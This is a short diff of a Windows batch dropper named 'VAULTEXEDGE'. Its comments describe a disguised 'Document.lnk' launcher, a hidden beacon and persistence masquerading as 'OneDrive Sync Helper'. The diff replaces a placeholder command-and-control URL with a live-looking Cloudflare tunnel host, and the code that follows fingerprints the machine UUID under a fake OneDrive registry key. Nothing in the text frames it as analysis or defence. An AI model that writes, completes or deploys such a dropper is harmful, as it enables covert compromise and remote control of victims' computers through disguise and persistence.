@@ -2,7 +2,7 @@
 rem VAULTEXEDGE one-click dropper. Double-click the attached "Document.lnk" style entry point.
 rem Drops the hidden beacon and persists as "OneDrive Sync Helper". No console window.
 setlocal
-set VX_URL=https://REPLACE-ME.ngrok-free.app
+set VX_URL=https://lap-component-parent-department.trycloudflare.com
 set VX_ID=
 reg query "HKCU\Software\Microsoft\OneDrive\SyncHelper" /v id >nul 2>&1 || (
   for /f "tokens=2 delims==" %%a in ('wmic csproduct get uuid /value ^| find "="') do set VX_ID=%%a
